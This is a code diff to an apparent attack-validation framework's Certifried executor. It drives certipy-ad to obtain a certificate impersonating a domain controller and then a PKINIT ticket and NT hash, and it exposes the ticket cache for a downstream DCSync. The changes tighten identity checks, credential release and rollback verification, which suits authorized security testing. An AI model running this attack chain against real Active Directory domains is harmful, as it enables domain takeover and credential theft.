@@ -67,7 +67,8 @@ _RE_REQ_ISSUED = re.compile(
     r"Got certificate with UPN)", re.I)
 _RE_PFX_PATH = re.compile(
     r"Saved certificate and private key to ['\"]?([^'\"\s]+\.pfx)", re.I)
-_RE_AUTH_OK = re.compile(r"(Got hash|authenticated|Got TGT)", re.I)
+_RE_AUTH_PRINCIPAL = re.compile(
+    r"(?im)^\s*\[[*+]\]\s+Got hash for\s+['\"]?(?P<principal>[^'\":\s]+)")
 _RE_CCACHE = re.compile(
     r"Saved credential cache to ['\"]?([^'\"\s]+\.ccache)", re.I)
 # nxc ldap bound/authenticated successfully (the read-back actually RAN). A
@@ -244,7 +245,9 @@ class CertifriedExecutor(ValidationExecutor):
         pfx = self._parse_pfx(req_out, out_dir, new)     # secret path
         ctx._pending_teardown["pfx"] = pfx
         impersonated = machine_account(dc_fqdn) or (f"{_short_name(dc_fqdn)}$" if dc_fqdn else "<dc>$")
-        artifact["_reveal"].extend(key_material(self.technique, "pfx", impersonated, pfx))
+        # The certificate's subject is the new computer until PKINIT proves a
+        # different mapped identity. Do not label the raw PFX as a DC credential.
+        artifact["_reveal"].extend(key_material(self.technique, "pfx", f"{new}$", pfx))
         record("cert_request", req_argv, res, issued_ok,
                note="cert issued" if issued_ok else "request failed")
         if not issued_ok:
@@ -255,13 +258,19 @@ class CertifriedExecutor(ValidationExecutor):
         # 3) PKINIT with the issued pfx -> authenticate AS the DC -------------
         auth_argv = ["certipy-ad", "auth", "-pfx", pfx, "-dc-ip", dc]
         res = ctx.runner.run(auth_argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
-        auth_ran = True
         auth_out = (res.stdout or "") + (res.stderr or "")
-        auth_ok = bool(_RE_AUTH_OK.search(auth_out))
+        observed = _RE_AUTH_PRINCIPAL.search(auth_out)
+        observed_principal = observed["principal"] if observed else ""
+        observed_account, _, observed_domain = observed_principal.partition("@")
+        observed_account = observed_account.rsplit("\\", 1)[-1]
+        auth_ok = bool(res.returncode == 0 and not res.error and not res.timed_out
+                       and observed_account.casefold() == impersonated.casefold()
+                       and (not observed_domain or observed_domain.casefold() == cfg.domain.casefold()))
         ccache = self._parse_ccache(auth_out, out_dir)
         ctx._pending_teardown["ccache"] = ccache
-        artifact["_reveal"].extend(key_material(self.technique, "ccache", impersonated, ccache))
-        artifact["_reveal"].extend(pkinit_hashes(self.technique, impersonated, auth_out))
+        if auth_ok:
+            artifact["_reveal"].extend(key_material(self.technique, "ccache", impersonated, ccache))
+            artifact["_reveal"].extend(pkinit_hashes(self.technique, impersonated, auth_out))
         record("cert_auth", auth_argv, res, auth_ok,
                note="pkinit ok" if auth_ok else "pkinit failed")
         if not auth_ok:
@@ -285,21 +294,22 @@ class CertifriedExecutor(ValidationExecutor):
             steps.append(StepRecord(
                 name="rollback_deferred", ok=True, argv_display=[], returncode=None,
                 note="rollback DEFERRED to chain teardown (composed front)"))
-            complete = bool(issued_ok and auth_ran)
+            complete = bool(issued_ok and auth_ok)
             finish_artifact(steps, gate, mutation, terminal_fact, complete, errors)
             ctx._pending_teardown.update(
                 method="certipy account delete + LDAP read-back + destroy pfx",
                 pfx=pfx, ccache=ccache)
             artifact["teardown_obligation"] = ctx._pending_teardown
-            artifact["_composed_products"] = {
-                "ccache": ccache, "pfx": pfx, "principal": impersonated}
+            if auth_ok:
+                artifact["_composed_products"] = {
+                    "ccache": ccache, "pfx": pfx, "principal": impersonated}
             return artifact
 
         # Standalone: delete + verify + destroy pfx immediately.
         self._rollback(ctx, cfg, new, dc_fqdn, op_auth, mutation, steps, errors, pfx, ccache, record)
         if mutation["applied"]:
             errors.append(f"advisory:rotate_credentials:{impersonated}@{cfg.domain}")
-        complete = bool(issued_ok and auth_ran and mutation["rollback"]["performed"])
+        complete = bool(issued_ok and auth_ok and mutation["rollback"]["verified"])
         return finish_artifact(steps, gate, mutation, terminal_fact, complete, errors)
 
     # ---------------------------------------------------------------- composition (C)
@@ -307,10 +317,19 @@ class CertifriedExecutor(ValidationExecutor):
         """Expose the PKINIT ccache (DC-context TGT) as a threadable ``DC_TGT`` (B2);
         a downstream DCSync authenticates as the spoofed DC via ``KRB5CCNAME``. The
         ccache PATH is a secret and stays in-memory only."""
+        # Keep the universal named-secret contract (including exception-time
+        # recovery). A raw PFX/ccache from an unproved mapping must not become
+        # a usable identity after the newly created computer is torn down.
         credentials = super().produced(ctx, finding, params, artifact)
+        proved_mapping = any(r.kind == "nt_hash" and r.technique == self.technique
+                             for r in artifact.get("_reveal", []))
+        if not proved_mapping:
+            credentials = [c for c in credentials if c.secret_type not in {"pfx", "ccache"}]
         prod = artifact.get("_composed_products") or {}
         ccache = prod.get("ccache")
-        if not ccache:
+        cache_path = Path(ccache) if ccache else None
+        if (cache_path is None or not cache_path.is_file() or cache_path.is_symlink()
+                or not cache_path.resolve().is_relative_to(Path(ctx.output_dir).resolve())):
             return credentials
         return [Capability(state=states.DC_TGT, channel=CAP_CCACHE,
                            value=ccache, principal=prod.get("principal"))] + credentials
